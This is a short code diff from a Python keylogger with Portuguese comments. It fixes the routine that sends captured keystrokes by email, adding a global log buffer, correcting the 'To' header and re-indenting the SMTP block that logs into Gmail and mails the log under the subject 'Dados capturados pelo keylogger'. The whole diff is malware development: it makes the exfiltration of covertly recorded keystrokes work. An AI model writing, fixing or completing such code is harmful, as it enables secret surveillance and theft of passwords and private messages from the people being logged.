@@ -3,6 +3,8 @@ import smtplib
 from email.mime.text import MIMEText
 from threading import Timer
 
+log = ""
+
 #CONFIGURAÇÕES DE E-MAIL
 EMAIL_ORIGEM = ""
 EMAIL_DESTINO = ""
@@ -14,15 +16,15 @@ def enviar_email():
         msg = MIMEText(log)
         msg['SUBJECT'] = "Dados capturados pelo keylogger"
         msg['FROM'] = EMAIL_ORIGEM
-        msg[To] = EMAIL_DESTINO
-    try:
-        server = smtplib.SMTP("smtp.gmail.com", 587)
-        server.starttls()
-        server.login(EMAIL_ORIGEM, SENHA_EMAIL)
-        server.send_message(msg)
-        server.quit()
-    except Exception as e:
-        print("Erro ao enviar", e)
+        msg['To'] = EMAIL_DESTINO
+        try:
+            server = smtplib.SMTP("smtp.gmail.com", 587)
+            server.starttls()
+            server.login(EMAIL_ORIGEM, SENHA_EMAIL)
+            server.send_message(msg)
+            server.quit()
+        except Exception as e:
+            print("Erro ao enviar", e)
 
     log = ""
 
